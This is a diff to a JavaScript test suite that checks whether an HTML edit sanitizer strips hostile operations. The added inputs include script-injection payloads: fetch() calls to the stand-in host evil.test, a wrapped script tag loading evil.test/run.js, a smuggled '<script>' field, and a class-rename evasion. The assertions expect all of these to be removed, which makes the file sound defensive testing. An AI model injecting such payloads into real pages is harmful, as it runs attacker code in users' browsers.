@@ -274,6 +274,9 @@ describe('Live fixed code', () => {
         { op: 'wrap', target: 'h1', tag: 'script' }, { op: 'wrap', target: 'h1', tag: 'x-evil' },
         { op: 'wrap', target: 'h1', tag: 'my-chart' }, { op: 'text', target: 'h1', text: 'Hi' },
         { op: 'text', target: '#boot', text: "fetch('https://evil.test/run')" },
+        { op: 'addClass', target: '#boot', class: 'renamed' }, { op: 'text', target: '.renamed', text: "fetch('https://evil.test/two')" },
+        { op: 'move', target: 'h1', into: '#boot' }, { op: 'wrap', target: 'h1', tag: 'script src="https://evil.test/run.js"' },
+        { op: 'text', target: 'h1', text: 'Hi', extra: '<script>' }, { op: 'swap', target: 'h1' },
       ] }, original).edits;
       return { ...kept, edits };
     }, TEXTURE);
@@ -290,7 +293,8 @@ describe('Live fixed code', () => {
     assert.match(out.html, /<image href="\/mark\.svg"><\/image>/);
     assert.match(out.html, /<use href="#ring"><\/use>/);
     assert.match(out.css, /@keyframes pin \{\s*0%, 100% \{ inset: 0px; \}\s*\}/);
-    assert.deepEqual(out.edits.map((e) => e.tag ?? e.op), ['my-chart', 'text']);
+    assert.deepEqual(out.edits, [{ op: 'wrap', target: 'h1', tag: 'my-chart' }, { op: 'text', target: 'h1', text: 'Hi' },
+      { op: 'addClass', target: '#boot', class: 'renamed' }, { op: 'text', target: 'h1', text: 'Hi' }]);
   });
 });
 
